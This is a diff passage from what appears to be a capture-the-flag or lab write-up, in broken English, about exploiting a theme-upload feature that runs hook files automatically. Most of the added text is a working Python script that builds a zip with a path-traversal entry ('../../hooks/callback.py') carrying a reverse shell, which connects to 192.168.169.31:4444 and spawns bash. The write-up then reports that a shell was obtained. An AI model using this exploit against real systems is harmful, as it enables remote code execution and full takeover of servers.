@@ -165,5 +165,45 @@ A shell may include optional automation hooks — the theme worker applies these
 
 This tells us all we need to know to run scripts. It tells us to upload a zip file which contain a json file. while file has optional automation hooks, this means files in hook folder, we be run as soon as files are there. So we didnt have to manually run it.
 
+And even after many try i failed do it.
+So, use this script to create zip,
+```sh
+import json
+import zipfile
+
+LHOST = "192.168.169.31"
+LPORT = 4444
+
+manifest = {
+    "name": "shoreline-update",
+    "assets": []
+}
+
+callback = f'''
+import os
+import pty
+import socket
+
+sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+sock.connect(({LHOST!r}, {LPORT}))
+
+for descriptor in (0, 1, 2):
+    os.dup2(sock.fileno(), descriptor)
+
+pty.spawn("/bin/bash")
+'''
+
+with zipfile.ZipFile("reverse-shell.zip", "w") as archive:
+    archive.writestr("shell.json", json.dumps(manifest))
+    archive.writestr("../../hooks/callback.py", callback)
+
+print("Created reverse-shell.zip")
+```
+
+And we uploaded the zip,
+![10](10.png)
+
+and got shell.
+![11](11.png)
 
 
